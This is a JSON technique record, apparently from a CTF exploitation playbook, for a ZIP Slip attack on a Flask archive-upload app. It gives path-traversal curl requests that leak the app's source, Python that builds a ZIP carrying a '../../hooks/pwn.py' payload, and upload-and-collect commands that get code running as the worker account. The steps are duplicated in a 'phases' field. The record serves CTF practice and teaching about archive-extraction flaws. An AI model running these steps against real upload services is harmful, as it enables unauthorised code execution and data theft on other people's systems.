@@ -1,0 +1,283 @@
+{
+  "schema_version": "1.0",
+  "record_scope": "technique",
+  "search_visibility": "technique",
+  "aliases": [],
+  "related_techniques": [],
+  "required_evidence": [],
+  "prerequisite_checks": [],
+  "tool_details": [],
+  "expected_results": {
+    "success_criteria": [],
+    "artifacts": [],
+    "confidence": ""
+  },
+  "failure_modes": [],
+  "difficulty_rationale": "",
+  "estimated_time": {
+    "min_minutes": 0,
+    "max_minutes": 0,
+    "notes": ""
+  },
+  "secrets_policy": {
+    "scope": "technique",
+    "contains_live_secrets": false,
+    "redaction": "flags,credentials,tokens,private_keys",
+    "challenge_context_ref": ""
+  },
+  "challenge_context": {},
+  "quality_flags": [
+    "missing_required_evidence",
+    "missing_estimated_time"
+  ],
+  "id": "zip-slip-to-watched-hook-directory-rce",
+  "technique_id": "TECH-85022B090D496C6E",
+  "name": "ZIP Slip into a watched hook directory",
+  "category": "web",
+  "schema_category": "",
+  "subcategory": "archive_upload",
+  "platform": "Archive-upload web app with a background hook worker",
+  "difficulty": "medium",
+  "os": "",
+  "services": [],
+  "technologies": [
+    "Python",
+    "ZIP",
+    "Flask",
+    "background workers"
+  ],
+  "description": "A manifest validator may inspect only the assets declared in a JSON file while the extractor writes every archive entry using its original name. Instead of targeting the web root, use a traversal entry to write into a directory watched by a background worker that executes *.py, *.sh, or similar files. The worker deletes and runs the hook out of process, turning the archive upload into code execution as the worker account.",
+  "concept": "Use ZIP Slip to place an executable hook in a watched directory and retrieve the flag from the worker's user context.",
+  "objective": "Use ZIP Slip to place an executable hook in a watched directory and retrieve the flag from the worker's user context.",
+  "prerequisites": [],
+  "indicators": [
+    "Upload endpoint extracts an archive after validating a manifest",
+    "Extraction uses os.path.join(shell_dir, entry_name) or equivalent without containment checks",
+    "Source tree contains a hooks/ or jobs/ directory and a worker that polls and executes files",
+    "Manifest validation only checks declared assets, not all archive entries"
+  ],
+  "flag_method": {
+    "method": "Read the flag from the worker account's home or from output written into a web-served directory.",
+    "location": "Worker user's home directory or web-accessible output file",
+    "format": "PREFIX{placeholder_body}"
+  },
+  "lessons_learned": [
+    "Validating a manifest does not validate every archive entry; undeclared traversal entries are still extracted.",
+    "ZIP Slip does not have to target the web root; a watched hook directory is often a more reliable execution sink.",
+    "Background workers that execute dropped files turn a file-write primitive into code execution.",
+    "Derive the real base directory from leaked source or an existing shell id instead of guessing absolute paths."
+  ],
+  "negative_results": [],
+  "source": {
+    "repository": "local",
+    "author": "ctf-hunter session",
+    "retrieved_at": "2026-12-02"
+  },
+  "source_urls": [],
+  "source_repository": "local",
+  "author": "ctf-hunter session",
+  "license": "",
+  "verification": {
+    "status": "tested",
+    "tested": true,
+    "notes": "Reproduced on a Flask archive-upload portal: a manifest-only validator accepted a ZIP containing ../../hooks/pwn.py; the extractor wrote it into the worker's hooks directory; the worker executed it and the flag was read from the roomservice user's home.",
+    "evidence": "Uploaded archive with shell.json plus ../../hooks/pwn.py; /shells/<id>/out.txt later contained uid=996(roomservice) and the flag from /home/roomservice/flag.txt (redacted here).",
+    "method": "",
+    "independent": false,
+    "reproduced_at": "",
+    "evidence_level": "",
+    "reviewer": "",
+    "updated_at": "2026-12-02T06:48:27.565321+00:00"
+  },
+  "validation_status": "partially_verified",
+  "validation_notes": "Reproduced on a Flask archive-upload portal: a manifest-only validator accepted a ZIP containing ../../hooks/pwn.py; the extractor wrote it into the worker's hooks directory; the worker executed it and the flag was read from the roomservice user's home. Uploaded archive with shell.json plus ../../hooks/pwn.py; /shells/<id>/out.txt later contained uid=996(roomservice) and the flag from /home/roomservice/flag.txt (redacted here).",
+  "when": {
+    "signals": [
+      "Authenticated archive upload with a manifest file",
+      "A background worker executes scripts dropped into a known directory",
+      "Direct webshell upload is blocked or the web root is not writable"
+    ],
+    "services": [
+      "http"
+    ],
+    "os": "Linux",
+    "not_for": []
+  },
+  "steps": [
+    {
+      "id": "leak-source-and-worker",
+      "order": 1,
+      "phase": "recon",
+      "title": "Leak the upload handler and worker source",
+      "action": "Use any available source-disclosure or LFI primitive to read the upload handler and the worker. Identify the extraction sink, the watched directory, the file extensions the worker executes, and the poll interval.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "curl --path-as-is 'http://TARGET/shells/..%2fapp.py'; curl --path-as-is 'http://TARGET/shells/..%2ftheme_worker.py'",
+      "commands": [
+        {
+          "shell": "curl --path-as-is 'http://TARGET/shells/..%2fapp.py'; curl --path-as-is 'http://TARGET/shells/..%2ftheme_worker.py'",
+          "description": "",
+          "expected": "Extraction code with unsanitized entry names and a worker globbing hooks/*.py."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "Extraction code with unsanitized entry names and a worker globbing hooks/*.py.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Use error messages, stack traces, or directory listing to infer the layout.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "craft-manifest-plus-traversal-entry",
+      "order": 2,
+      "phase": "exploitation",
+      "title": "Craft an archive with a valid manifest and a traversal hook",
+      "action": "Create a valid manifest that satisfies the uploader. Add an undeclared entry whose name traverses from the extraction directory into the watched hooks directory. Keep the hook self-contained and write its output to a web-served directory or a known readable path.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "",
+      "commands": [],
+      "code": "import zipfile, json\npayload = '''import os\nbase = os.getcwd()\nd = os.path.join(base, 'shells', 'pwn')\nos.makedirs(d, exist_ok=True)\nopen(os.path.join(d, 'out.txt'), 'w').write(os.popen('id').read())\n'''\nwith zipfile.ZipFile('hook.zip', 'w') as z:\n    z.writestr('shell.json', json.dumps({'name': 'x', 'assets': []}))\n    z.writestr('../../hooks/pwn.py', payload)",
+      "language": "python",
+      "tool": "",
+      "expected": "An archive that passes manifest validation but writes pwn.py into the watched directory.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Adjust the traversal depth to the real layout; try ../../hooks/, ../../../hooks/, or an absolute path if the extractor permits it.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "upload-wait-and-collect",
+      "order": 3,
+      "phase": "exploitation",
+      "title": "Upload, wait for the worker, and collect output",
+      "action": "Upload the archive with the authenticated session. Wait longer than the worker poll interval. Then retrieve the output file from a web-served path or read it through the source-disclosure primitive.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "curl -b cookies.txt -F 'shell=@hook.zip;filename=shell.zip' 'http://TARGET/upload'; sleep 25; curl -b cookies.txt 'http://TARGET/shells/pwn/out.txt'",
+      "commands": [
+        {
+          "shell": "curl -b cookies.txt -F 'shell=@hook.zip;filename=shell.zip' 'http://TARGET/upload'; sleep 25; curl -b cookies.txt 'http://TARGET/shells/pwn/out.txt'",
+          "description": "",
+          "expected": "Command output from the worker account, including the flag."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "Command output from the worker account, including the flag.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "If the output path is unknown, have the hook write into an existing shell directory or scan common app roots for theme_worker.py.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "leak-source-and-worker",
+      "order": 1,
+      "phase": "recon",
+      "title": "Leak the upload handler and worker source",
+      "action": "Use any available source-disclosure or LFI primitive to read the upload handler and the worker. Identify the extraction sink, the watched directory, the file extensions the worker executes, and the poll interval.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "curl --path-as-is 'http://TARGET/shells/..%2fapp.py'; curl --path-as-is 'http://TARGET/shells/..%2ftheme_worker.py'",
+      "commands": [
+        {
+          "shell": "curl --path-as-is 'http://TARGET/shells/..%2fapp.py'; curl --path-as-is 'http://TARGET/shells/..%2ftheme_worker.py'",
+          "description": "",
+          "expected": "Extraction code with unsanitized entry names and a worker globbing hooks/*.py."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "Extraction code with unsanitized entry names and a worker globbing hooks/*.py.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Use error messages, stack traces, or directory listing to infer the layout.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "craft-manifest-plus-traversal-entry",
+      "order": 2,
+      "phase": "exploitation",
+      "title": "Craft an archive with a valid manifest and a traversal hook",
+      "action": "Create a valid manifest that satisfies the uploader. Add an undeclared entry whose name traverses from the extraction directory into the watched hooks directory. Keep the hook self-contained and write its output to a web-served directory or a known readable path.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "",
+      "commands": [],
+      "code": "import zipfile, json\npayload = '''import os\nbase = os.getcwd()\nd = os.path.join(base, 'shells', 'pwn')\nos.makedirs(d, exist_ok=True)\nopen(os.path.join(d, 'out.txt'), 'w').write(os.popen('id').read())\n'''\nwith zipfile.ZipFile('hook.zip', 'w') as z:\n    z.writestr('shell.json', json.dumps({'name': 'x', 'assets': []}))\n    z.writestr('../../hooks/pwn.py', payload)",
+      "language": "python",
+      "tool": "",
+      "expected": "An archive that passes manifest validation but writes pwn.py into the watched directory.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Adjust the traversal depth to the real layout; try ../../hooks/, ../../../hooks/, or an absolute path if the extractor permits it.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "upload-wait-and-collect",
+      "order": 3,
+      "phase": "exploitation",
+      "title": "Upload, wait for the worker, and collect output",
+      "action": "Upload the archive with the authenticated session. Wait longer than the worker poll interval. Then retrieve the output file from a web-served path or read it through the source-disclosure primitive.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "curl -b cookies.txt -F 'shell=@hook.zip;filename=shell.zip' 'http://TARGET/upload'; sleep 25; curl -b cookies.txt 'http://TARGET/shells/pwn/out.txt'",
+      "commands": [
+        {
+          "shell": "curl -b cookies.txt -F 'shell=@hook.zip;filename=shell.zip' 'http://TARGET/upload'; sleep 25; curl -b cookies.txt 'http://TARGET/shells/pwn/out.txt'",
+          "description": "",
+          "expected": "Command output from the worker account, including the flag."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "Command output from the worker account, including the flag.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "If the output path is unknown, have the hook write into an existing shell directory or scan common app roots for theme_worker.py.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "curl",
+    "python3",
+    "zipfile"
+  ],
+  "playbook_type": "technique",
+  "success_count": 2,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-12-02T06:48:27.566632+00:00",
+  "updated_at": "2026-12-02T06:48:27.597434+00:00"
+}
